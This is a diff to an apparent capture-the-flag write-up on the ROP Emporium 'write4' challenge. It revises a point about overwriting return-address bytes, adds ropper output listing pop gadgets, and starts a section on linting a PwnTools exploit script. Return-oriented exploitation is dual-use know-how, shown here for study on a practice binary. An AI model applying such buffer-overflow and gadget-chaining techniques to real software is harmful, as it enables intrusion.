@@ -104,7 +104,7 @@ $ sudo dmesg -C
 
 Then I fed the vulnerable program 40 bytes of "A...B...C...D..." followed by
 "XXXXX" to potentially overwrite the low-order 5 bytes of the return address,
-leaving the `0x000000` of the original canonical address intact.
+leaving the high-order 3 bytes of the original canonical address intact.
 
 ```sh
 $ ./write4
@@ -159,3 +159,36 @@ for, if we bear in mind the differences between Intel and AT&T syntax.
 
 To weaponize the gadget above, it would help to first pop our file path into
 `r14` and later move `r15` into `rdi` before calling `print_file()`.
+
+```sh
+$ ropper -f write4 --search pop
+[INFO] Load gadgets for section: LOAD
+[LOAD] loading... 100%
+[LOAD] removing double gadgets... 100%
+[INFO] Searching for gadgets: pop
+
+[INFO] File: write4
+0x000000000040068c: pop r12; pop r13; pop r14; pop r15; ret;
+0x000000000040068e: pop r13; pop r14; pop r15; ret;
+0x0000000000400690: pop r14; pop r15; ret;
+0x0000000000400692: pop r15; ret;
+0x000000000040057b: pop rbp; mov edi, 0x601038; jmp rax;
+0x000000000040057b: pop rbp; mov edi, 0x601038; jmp rax; nop dword ptr [rax + rax]; pop rbp; ret;
+0x00000000004005bd: pop rbp; mov edi, 0x601038; jmp rax; nop dword ptr [rax]; pop rbp; ret;
+0x000000000040068b: pop rbp; pop r12; pop r13; pop r14; pop r15; ret;
+0x000000000040068f: pop rbp; pop r14; pop r15; ret;
+0x0000000000400588: pop rbp; ret;
+0x0000000000400693: pop rdi; ret;
+0x0000000000400691: pop rsi; pop r15; ret;
+0x000000000040068d: pop rsp; pop r13; pop r14; pop r15; ret;
+```
+
+## Robust Scripting
+
+The previous scripts were quick-and-dirty. This time I'm applying best
+practices. Star imports like `from pwn import *` are anathema because they
+pollute the namespace, but PwnTools exploits nearly always start with that. This
+time I will use `pylint` for linting and `mypy` for type checking as if this
+were a robust script for use at work.
+
+It may be a waste of time, but the experiment seems worthwhile.
